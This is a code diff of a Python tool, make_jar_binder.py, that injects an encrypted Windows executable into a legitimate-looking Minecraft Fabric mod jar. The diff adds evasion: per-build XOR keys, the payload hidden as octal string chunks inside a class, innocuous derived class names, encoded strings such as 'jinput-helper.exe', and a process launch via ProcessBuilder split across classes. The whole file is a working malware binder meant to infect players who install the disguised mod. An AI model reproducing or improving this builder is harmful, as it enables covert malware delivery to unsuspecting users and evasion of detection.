@@ -1,16 +1,18 @@
 #!/usr/bin/env python3
-"""make_jar_binder.py — assemble the mod-jar binder.
+"""make_jar_binder.py - assemble the mod-jar binder.
 
 Two modes:
   standalone  no decoy: a fresh Fabric mod carrying our entrypoint.
   merge       decoy is a real jar with fabric.mod.json: everything from the
               decoy is kept byte-for-byte, our entrypoint is appended to its
-              "main" entrypoint list, and our class + payload are added.
+              "main" entrypoint list, and our classes are added.
 
-The entrypoint class is generated per build:
-  - package/class derived from the mod id (no telltale names),
-  - the bridge payload XOR-encrypted with a fresh random key each build,
-  - sensitive strings stored XOR-encoded, the process launched reflectively.
+The loader is generated per build from a multi-class template:
+  - package/class names derived from the mod id (no telltale names),
+  - the bridge payload stored as encoded text chunks inside a class (no
+    opaque binary asset), XOR key fresh per build,
+  - write and process start live in separate classes,
+  - short strings stored encoded.
 
 Usage:
   make_jar_binder.py --name "Sodium-0.5.8.jar" --bridge bridge.exe \
@@ -29,6 +31,7 @@ import sys
 import zipfile
 
 STR_MASK = 0x2A
+CHUNK_CHARS = 30000   # worst case 2 bytes/char in the constant pool (< 65535)
 
 
 def sanitize(ident: str) -> str:
@@ -86,12 +89,35 @@ def hx_list(data, per=16):
                               for i in range(0, len(data), per))
 
 
-def compile_java(src: str, stubs: str, classes: str) -> None:
+def octal_literal(data: bytes) -> str:
+    # Always 3-digit octal: unambiguous next to any following digit.
+    return "".join("\\%03o" % b for b in data)
+
+
+def split_classes(template: str) -> dict:
+    parts, cur, buf = {}, None, []
+    marker = "// @@CLASS "
+    for line in template.splitlines(keepends=True):
+        if line.startswith(marker):
+            if cur:
+                parts[cur] = "".join(buf).strip("\n") + "\n"
+            cur = line[len(marker):].strip()
+            buf = []
+        else:
+            buf.append(line)
+    if cur:
+        parts[cur] = "".join(buf).strip("\n") + "\n"
+    return parts
+
+
+def compile_java(srcs, stubs: str, classes: str, outdir: str) -> None:
+    import shutil
+    shutil.rmtree(classes, ignore_errors=True)   # stale classes from an older template must not ship
     os.makedirs(classes, exist_ok=True)
     for release in ("8", "11"):
         r = subprocess.run(["javac", "--release", release, "-nowarn",
-                            "-sourcepath", stubs, "-d", classes, src],
-                           capture_output=True, text=True)
+                            "-sourcepath", stubs, "-d", classes] + srcs,
+                           capture_output=True, text=True, cwd=outdir)
         if r.returncode == 0:
             return
     sys.exit(f"[!] javac failed:\n{r.stdout}{r.stderr}")
@@ -113,8 +139,7 @@ def main():
     if not os.path.isfile(args.bridge):
         sys.exit(f"[!] bridge not found: {args.bridge}")
 
-    entries = []
-    meta = None
+    entries, meta = [], None
     if args.decoy:
         if not os.path.isfile(args.decoy):
             sys.exit(f"[!] decoy not found: {args.decoy}")
@@ -138,47 +163,57 @@ def main():
 
     modid, ver = mod_identity(args.name, meta)
     pkg = f"{modid}.core"
-    cls = "Bootstrap"
-    entry = f"{pkg}.{cls}"
-    resource = f"assets/{modid}/native/libjinput.bin"
+    entry = f"{pkg}.Bootstrap"
+    pkg_path = pkg.replace(".", "/")
 
     # Fresh random key per build: K1[i] ^ K2[i] == key[i].
     key = bytes(random.randrange(256) for _ in range(16))
     mask = bytes(random.randrange(256) for _ in range(len(key)))
     k1 = bytes(a ^ b for a, b in zip(key, mask))
-    k2 = mask
 
     with open(args.bridge, "rb") as f:
         bridge = f.read()
     payload = bytes(b ^ key[i % len(key)] for i, b in enumerate(bridge))
+    chunks = [octal_literal(payload[i:i + CHUNK_CHARS])
+              for i in range(0, len(payload), CHUNK_CHARS)]
 
     tmpl = open(args.template, encoding="utf-8").read()
     subs = {
         "__PACKAGE__": pkg,
-        "__CLASS__": cls,
         "__MODID__": modid,
-        "__RESOURCE__": resource,
         "__KEY1__": hx_list(list(k1)),
-        "__KEY2__": hx_list(list(k2)),
-        "__S_EXE__": ints_of("jinput-helper.exe"),
-        "__S_DIR__": ints_of("java-native-"),
-        "__S_PB__": ints_of("java.lang.ProcessBuilder"),
-        "__S_ALIVE__": ints_of("isAlive"),
+        "__KEY2__": hx_list(list(mask)),
+        "__T1__": ints_of("TEMP"),
+        "__T2__": ints_of("java.io.tmpdir"),
+        "__T3__": ints_of("java-native-"),
+        "__T4__": ints_of("jinput-helper.exe"),
+        "__T5__": ints_of("java.lang.ProcessBuilder"),
+        "__T6__": ints_of("directory"),
+        "__T7__": ints_of("start"),
+        "__T8__": ints_of("isAlive"),
+        "__PAYLOAD__": ",\n".join(f'        "{c}"' for c in chunks),
     }
     for k, v in subs.items():
         tmpl = tmpl.replace(k, v)
 
     work = os.path.abspath(args.work)
-    src_dir = os.path.join(work, "src", *pkg.split("."))
+    src_root = os.path.join(work, "src")
+    pkg_src = os.path.join(src_root, *pkg.split("."))
+    if os.path.isdir(src_root):
+        import shutil
+        shutil.rmtree(src_root)
+    os.makedirs(pkg_src, exist_ok=True)
+    srcs = []
+    for cls, body in split_classes(tmpl).items():
+        path = os.path.join(pkg_src, cls + ".java")
+        with open(path, "w", encoding="utf-8", newline="\n") as f:
+            f.write(body)
+        srcs.append(os.path.relpath(path, work))
+
     classes = os.path.join(work, "classes")
-    os.makedirs(src_dir, exist_ok=True)
-    src = os.path.join(src_dir, cls + ".java")
-    with open(src, "w", encoding="utf-8", newline="\n") as f:
-        f.write(tmpl)
-    compile_java(src, args.stubs, classes)
+    compile_java(srcs, os.path.abspath(args.stubs), classes, work)
 
     pkg_dir = os.path.join(classes, *pkg.split("."))
-    pkg_path = pkg.replace(".", "/")
     class_entries = []
     for f in sorted(os.listdir(pkg_dir)):
         if f.endswith(".class"):
@@ -191,15 +226,14 @@ def main():
         meta = merge_metadata(meta, entry)
 
     # Replace anything of ours in the decoy, then append. fabric.mod.json is
-    # replaced wholesale — a duplicate entry would let the loader read the
+    # replaced wholesale - a duplicate entry would let the loader read the
     # original metadata and never see our entrypoint.
     def ours(n):
-        return n.startswith(pkg_path + "/") or n == resource or n == "fabric.mod.json"
+        return n.startswith(pkg_path + "/") or n == "fabric.mod.json"
 
     entries = [(n, d) for (n, d) in entries if not ours(n)]
     entries.append(("fabric.mod.json", json.dumps(meta, indent=2).encode() + b"\n"))
     entries.extend(class_entries)
-    entries.append((resource, payload))
 
     os.makedirs(os.path.dirname(args.out) or ".", exist_ok=True)
     with zipfile.ZipFile(args.out, "w", zipfile.ZIP_DEFLATED) as z:
